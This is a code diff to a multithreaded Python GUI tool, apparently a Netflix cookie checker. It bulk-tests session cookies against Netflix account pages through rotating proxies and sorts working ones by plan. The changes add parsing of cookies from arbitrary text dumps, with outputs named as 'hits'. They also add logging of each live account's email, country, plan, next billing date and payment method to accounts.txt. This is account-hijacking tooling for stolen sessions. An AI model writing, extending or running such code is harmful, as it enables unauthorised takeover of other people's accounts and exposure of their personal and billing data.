@@ -14,7 +14,17 @@ from http.client import RemoteDisconnected
 from urllib.parse import urlparse
 from bs4 import BeautifulSoup
 from concurrent.futures import ThreadPoolExecutor, as_completed
-import sv_ttk
+try:
+    import sv_ttk
+except ImportError:
+    sv_ttk = None
+from cookie_parser import (
+    load_cookie_targets,
+    extract_cookies_from_text,
+    get_plan_folder,
+    extract_account_info,
+    format_cookie_filename,
+)
 
 # ─────────────────────────────────────────────────────────────
 # THEME
@@ -38,30 +48,6 @@ WHITE     = "#ffffff"
 # ─────────────────────────────────────────────────────────────
 # HELPERS (shared with both tabs)
 # ─────────────────────────────────────────────────────────────
-
-def decode_hex_escapes(s):
-    if not s:
-        return s
-    s = re.sub(r'\\x([0-9A-Fa-f]{2})', lambda m: chr(int(m.group(1), 16)), s)
-    s = re.sub(r'\\u([0-9A-Fa-f]{4})', lambda m: chr(int(m.group(1), 16)), s)
-    return s
-
-
-def extract_info(text):
-    patterns = {
-        "localizedPlanName": (
-            r'"localizedPlanName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,'
-            r'\s*"value"\s*:\s*"([^"]+)"'
-        ),
-        "emailAddress":    r'"emailAddress"\s*:\s*"([^"]+)"',
-        "countryOfSignup": r'"countryOfSignup"\s*:\s*"([^"]+)"',
-    }
-    result = {}
-    for key, pat in patterns.items():
-        m = re.search(pat, text)
-        result[key] = decode_hex_escapes(m.group(1)) if m else None
-    return result
-
 
 def is_netflix_account_url(url):
     """Netflix redirects valid /YourAccount sessions to /account."""
@@ -113,17 +99,18 @@ def load_cookie_fingerprints(folder):
     if not os.path.isdir(folder):
         return fingerprints
 
-    for filename in os.listdir(folder):
-        path = os.path.join(folder, filename)
-        if not os.path.isfile(path):
-            continue
-        try:
-            with open(path, "r", encoding="utf-8") as f:
-                fingerprint = cookie_fingerprint(json.load(f))
-                if fingerprint:
-                    fingerprints.add(fingerprint)
-        except Exception:
-            pass
+    for root, _, files in os.walk(folder):
+        for filename in files:
+            if not filename.lower().endswith(".json"):
+                continue
+            path = os.path.join(root, filename)
+            try:
+                with open(path, "r", encoding="utf-8") as f:
+                    fingerprint = cookie_fingerprint(json.load(f))
+                    if fingerprint:
+                        fingerprints.add(fingerprint)
+            except Exception:
+                pass
     return fingerprints
 
 
@@ -391,21 +378,32 @@ class ConverterTab(tk.Frame):
 
     def _pick_src(self):
         path = filedialog.askdirectory(title="Select cookies folder")
+        if not path:
+            path = filedialog.askopenfilename(
+                title="Or select cookie file",
+                filetypes=[("Cookie files", "*.txt *.json"), ("All files", "*.*")]
+            )
         if path:
             self.src_var.set(path)
 
     def _start(self):
         src = self.src_var.get()
-        if src == "No folder selected" or not os.path.isdir(src):
-            self.log.log("No valid source folder selected.", "err")
+        if src == "No folder selected" or not os.path.exists(src):
+            self.log.log("No valid source path selected.", "err")
             return
         threading.Thread(target=self._run, daemon=True).start()
 
     def _run(self):
-        src     = self.src_var.get()
+        src = self.src_var.get()
         out_dir = self.out_var.get().strip() or "json_cookies"
 
-        files = [f for f in os.listdir(src) if os.path.isfile(os.path.join(src, f))]
+        if os.path.isfile(src):
+            files = [os.path.basename(src)]
+            src_dir = os.path.dirname(src)
+        else:
+            files = [f for f in os.listdir(src) if os.path.isfile(os.path.join(src, f))]
+            src_dir = src
+
         total = len(files)
         if total == 0:
             self.log.log("Source folder is empty.", "warn")
@@ -415,7 +413,7 @@ class ConverterTab(tk.Frame):
         self._s_ok.set(0); self._s_appended.set(0); self._s_err.set(0)
         self.status_var.set("Converting…")
 
-        # Handle output dir
+        # Xu ly thu muc dau ra
         if self.clear_var.get() and os.path.isdir(out_dir):
             shutil.rmtree(out_dir)
             self.log.log(f"Cleared old output folder: {out_dir}", "warn")
@@ -426,47 +424,31 @@ class ConverterTab(tk.Frame):
         for i, filename in enumerate(files, 1):
             self.prog_var.set((i / total) * 100)
             self.status_var.set(f"Processing {i}/{total}: {filename}")
-            filepath = os.path.join(src, filename)
-            ftype    = identify_file(filepath)
-            dst      = os.path.join(out_dir, filename)
+            filepath = os.path.join(src_dir, filename)
 
             try:
-                if ftype == "json":
-                    with open(filepath, "r", encoding="utf-8") as f:
-                        data = json.load(f)
-                    if os.path.exists(dst):
-                        with open(dst, "r", encoding="utf-8") as f:
-                            existing = json.load(f)
-                        existing.extend(data)
-                        with open(dst, "w", encoding="utf-8") as f:
-                            json.dump(existing, f, indent=4)
-                        appended += 1
-                        self.log.log(f"[APPENDED]  {filename}", "info")
-                    else:
-                        shutil.copy(filepath, dst)
-                        converted += 1
-                        self.log.log(f"[COPIED]    {filename}", "ok")
-
-                elif ftype == "netscape":
-                    with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
-                        content = f.read()
-                    data = convert_netscape_to_json(content)
-                    if os.path.exists(dst):
-                        with open(dst, "r", encoding="utf-8") as f:
-                            existing = json.load(f)
-                        existing.extend(data)
-                        with open(dst, "w", encoding="utf-8") as f:
-                            json.dump(existing, f, indent=4)
-                        appended += 1
-                        self.log.log(f"[APPENDED]  {filename}", "info")
-                    else:
-                        with open(dst, "w", encoding="utf-8") as f:
-                            json.dump(data, f, indent=4)
-                        converted += 1
-                        self.log.log(f"[CONVERTED] {filename}", "ok")
-                else:
+                with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
+                    content = f.read()
+                extracted = extract_cookies_from_text(content, filename)
+                if not extracted:
                     errors += 1
-                    self.log.log(f"[ERROR]     {filename} — unrecognised format", "err")
+                    self.log.log(f"[ERROR]     {filename} — no cookies found", "err")
+                    continue
+
+                base = os.path.splitext(filename)[0]
+                if len(extracted) == 1 and filename.endswith(".json"):
+                    dst = os.path.join(out_dir, filename)
+                    with open(dst, "w", encoding="utf-8") as f:
+                        json.dump(extracted[0][1], f, indent=4)
+                    converted += 1
+                else:
+                    for idx, (label, cookies) in enumerate(extracted, 1):
+                        out_file = f"{base}_hit_{idx}.json" if len(extracted) > 1 else f"{base}.json"
+                        dst = os.path.join(out_dir, out_file)
+                        with open(dst, "w", encoding="utf-8") as f:
+                            json.dump(cookies, f, indent=4)
+                        converted += 1
+                self.log.log(f"[CONVERTED] {filename} ({len(extracted)} cookie(s))", "ok")
 
             except Exception as e:
                 errors += 1
@@ -477,8 +459,8 @@ class ConverterTab(tk.Frame):
             self._s_err.set(errors)
 
         self.prog_var.set(100)
-        self.status_var.set(f"Done — {converted} converted, {appended} appended, {errors} errors")
-        self.log.log(f"Conversion complete. {converted} new, {appended} appended, {errors} failed.", "ok")
+        self.status_var.set(f"Done — {converted} converted, {errors} errors")
+        self.log.log(f"Conversion complete. {converted} cookies converted, {errors} failed.", "ok")
 
 
 # ─────────────────────────────────────────────────────────────
@@ -517,7 +499,7 @@ class CheckerTab(tk.Frame):
         right.pack(side="left", fill="both", expand=True)
 
         # ── Left: Paths
-        self._field(left, "COOKIES FOLDER", "json_cookies", "_ck_dir")
+        self._field(left, "COOKIES SOURCE", "json_cookies", "_ck_dir", allow_file=True)
         self._field(left, "OUTPUT FOLDER",  "working_cookies", "_out_dir")
 
         # ── Threads
@@ -617,7 +599,7 @@ class CheckerTab(tk.Frame):
         self._stop_btn.pack(side="left", padx=8)
         self._stop_btn.config(state="disabled")
 
-    def _field(self, parent, label, default, attr):
+    def _field(self, parent, label, default, attr, allow_file=False):
         row = tk.Frame(parent, bg=CARD)
         row.pack(fill="x", pady=4)
         tk.Label(row, text=label, bg=CARD, fg=TEXT_DIM,
@@ -628,9 +610,17 @@ class CheckerTab(tk.Frame):
                        font=("segoe ui", 9), relief="flat",
                        insertbackground=RED)
         ent.pack(side="left", fill="x", expand=True, ipady=5)
-        make_button(row, "BROWSE",
-                    lambda v=var: v.set(filedialog.askdirectory() or v.get()),
-                    small=True).pack(side="left", padx=(4, 0))
+        if allow_file:
+            make_button(row, "FOLDER",
+                        lambda v=var: v.set(filedialog.askdirectory() or v.get()),
+                        small=True).pack(side="left", padx=(4, 0))
+            make_button(row, "FILE",
+                        lambda v=var: v.set(filedialog.askopenfilename(filetypes=[("Cookies", "*.txt *.json"), ("All files", "*.*")]) or v.get()),
+                        small=True).pack(side="left", padx=(4, 0))
+        else:
+            make_button(row, "BROWSE",
+                        lambda v=var: v.set(filedialog.askdirectory() or v.get()),
+                        small=True).pack(side="left", padx=(4, 0))
 
     def _toggle_proxy(self):
         state = "normal" if self._use_proxy.get() else "disabled"
@@ -700,14 +690,14 @@ class CheckerTab(tk.Frame):
     def _start(self):
         if self._running:
             return
-        ck_dir = self._ck_dir.get().strip()
-        if not os.path.isdir(ck_dir):
-            self.log.log(f"Cookies folder not found: {ck_dir}", "err")
+        ck_path = self._ck_dir.get().strip()
+        if not os.path.exists(ck_path):
+            self.log.log(f"Cookies source not found: {ck_path}", "err")
             return
 
-        files = [f for f in os.listdir(ck_dir) if os.path.isfile(os.path.join(ck_dir, f))]
-        if not files:
-            self.log.log("Cookies folder is empty.", "warn")
+        targets = load_cookie_targets(ck_path)
+        if not targets:
+            self.log.log(f"No valid cookies found in: {ck_path}", "warn")
             return
 
         if self._use_proxy.get() and not self._proxies:
@@ -715,73 +705,59 @@ class CheckerTab(tk.Frame):
             return
 
         self._running = True
-        self._stats   = dict(total=len(files), working=0, expired=0,
+        self._stats   = dict(total=len(targets), working=0, expired=0,
                              duplicate=0, extra=0, errors=0)
         self._proxy_idx = 0
         self._update_stats()
         self.prog_var.set(0)
         self._start_btn.config(state="disabled")
         self._stop_btn.config(state="normal")
-        self.log.log(f"Starting checker — {len(files)} cookie(s) | threads: {self._threads_var.get()}", "info")
+        self.log.log(f"Starting checker — {len(targets)} cookie(s) | threads: {self._threads_var.get()}", "info")
 
         threading.Thread(target=self._run_checker,
-                         args=(files, ck_dir), daemon=True).start()
+                         args=(targets,), daemon=True).start()
 
     def _stop(self):
         self._running = False
         self._status_var.set("Stopping…")
         self.log.log("Stop requested by user.", "warn")
 
-    def _run_checker(self, files, ck_dir):
+    def _run_checker(self, targets):
         out_dir = self._out_dir.get().strip() or "working_cookies"
         os.makedirs(out_dir, exist_ok=True)
         seen_cookie_fingerprints = load_cookie_fingerprints(out_dir)
         threads = self._threads_var.get()
         done = [0]
 
-        def process(filename):
+        def process(target):
             if not self._running:
                 return
-            filepath = os.path.join(ck_dir, filename)
-            try:
-                with open(filepath, "r", encoding="utf-8") as f:
-                    cookies = json.load(f)
-                fingerprint = cookie_fingerprint(cookies)
-            except json.JSONDecodeError:
-                with self._lock:
-                    self._stats["errors"] += 1
-                self.log.log(f"[INVALID JSON]  {filename}", "err")
-                self._tick(done, len(files))
-                return
-            except Exception as e:
-                with self._lock:
-                    self._stats["errors"] += 1
-                self.log.log(f"[ERROR]  {filename} — {e}", "err")
-                self._tick(done, len(files))
+            label, cookies = target
+            fingerprint = cookie_fingerprint(cookies)
+
+            info = self._check_cookie(cookies, label)
+            if info is None:
+                self._tick(done, len(targets))
                 return
 
-            result = self._check_cookie(cookies, filename)
-            if result is None:
-                self._tick(done, len(files))
-                return
+            plan = info["plan"]
+            email = info["email"]
+            country = info["country"]
+            next_bill = info["next_bill"]
+            payment = info["payment"]
+            extra_members = info["extra_members"]
 
-            plan, email, country, extra_members = result
+            out_name   = format_cookie_filename(country, email, plan, next_bill, payment, extra_members)
 
-            safe_email = re.sub(r'[<>:"/\\|?*]', '_', email or "unknown")
-            suffix     = " - Extra Membership" if extra_members else ""
-            out_name   = f"[{country}] [{safe_email}] - {plan}{suffix}.json"
-            out_path   = os.path.join(out_dir, out_name)
-
-            meta = {
-                "_comment": "Cookie checked by https://github.com/matheeshapathirana/Netflix-cookie-checker",
-                "Credits":  "Matheesha Pathirana",
-            }
-            cookies.append(meta)
+            plan_folder = get_plan_folder(plan)
+            plan_dir   = os.path.join(out_dir, plan_folder)
+            os.makedirs(plan_dir, exist_ok=True)
+            out_path   = os.path.join(plan_dir, out_name)
 
             with self._lock:
                 if (fingerprint and fingerprint in seen_cookie_fingerprints) or os.path.isfile(out_path):
                     self._stats["duplicate"] += 1
-                    self.log.log(f"[DUPLICATE]  {filename} | {plan} | {email}", "warn")
+                    self.log.log(f"[DUPLICATE]  {label} | {plan} | {email}", "warn")
                 else:
                     with open(out_path, "w", encoding="utf-8") as jf:
                         json.dump(cookies, jf, indent=4)
@@ -790,16 +766,35 @@ class CheckerTab(tk.Frame):
                     self._stats["working"] += 1
                     if extra_members:
                         self._stats["extra"] += 1
+
+                    # Ghi thong tin chi tiet tai khoan vao accounts.txt
+                    log_entry = (
+                        f"Email: {email}\n"
+                        f"Country: {country}\n"
+                        f"Plan: {plan}\n"
+                        f"Next Bill: {next_bill}\n"
+                        f"Payment: {payment}\n"
+                        f"Extra Member: {extra_members}\n"
+                        f"File: {out_name}\n"
+                        f"------------------------------------------------------------\n"
+                    )
+                    for log_target in (os.path.join(out_dir, "accounts.txt"), os.path.join(plan_dir, "accounts.txt")):
+                        try:
+                            with open(log_target, "a", encoding="utf-8") as af:
+                                af.write(log_entry)
+                        except Exception:
+                            pass
+
                     self.log.log(
-                        f"[WORKING]  [{country}] {filename} | {plan} | {email}"
+                        f"[WORKING]  [{country}] [{plan_folder}] {label} | Plan: {plan} | Email: {email} | Bill: {next_bill} | Pay: {payment}"
                         + (" | +EXTRA" if extra_members else ""), "ok"
                     )
 
             self._update_stats()
-            self._tick(done, len(files))
+            self._tick(done, len(targets))
 
         with ThreadPoolExecutor(max_workers=threads) as ex:
-            list(as_completed([ex.submit(process, f) for f in files]))
+            list(as_completed([ex.submit(process, t) for t in targets]))
 
         self._running = False
         self._start_btn.config(state="normal")
@@ -813,7 +808,7 @@ class CheckerTab(tk.Frame):
         )
 
     def _check_cookie(self, cookies, filename):
-        """Returns (plan, email, country, extra_members) or None if expired/failed."""
+        """Returns account info dict or None if expired/failed."""
         MAX_RETRIES = 3
         USE_PROXY   = self._use_proxy.get()
         url = "https://www.netflix.com/YourAccount"
@@ -866,33 +861,17 @@ class CheckerTab(tk.Frame):
                         return None
 
                     content = resp.text
-                    info    = extract_info(content)
                     soup    = BeautifulSoup(content, "lxml")
+                    info    = extract_account_info(content, soup)
 
-                    # Extra membership
+                    # Extra membership probe
                     em = session.get(
                         "https://www.netflix.com/accountowner/addextramember",
                         allow_redirects=False, timeout=20, proxies=request_proxies
                     )
-                    extra_members = em.status_code == 200
+                    info["extra_members"] = em.status_code == 200
 
-                    raw_plan = info.get("localizedPlanName")
-                    if raw_plan:
-                        plan = raw_plan.replace("miembro\xa0extra", "(Shared Extra Member)")
-                    else:
-                        page_text = soup.get_text()
-                        plan = next(
-                            (c for c in ("Premium", "Standard", "Basic") if c in page_text),
-                            "Unknown"
-                        )
-
-                    raw_email = info.get("emailAddress")
-                    email     = raw_email if raw_email else (
-                        (soup.select_one(".account-section-email") or type("", (), {"text": "Unknown"})()).text.strip()
-                    )
-                    country   = info.get("countryOfSignup") or "Unknown"
-
-                    return plan, email, country, extra_members
+                    return info
 
                 except (RequestException, ConnectionError, RemoteDisconnected) as e:
                     proxy_tag = f" | Proxy: {proxy_label(session.proxies)}" if USE_PROXY else ""
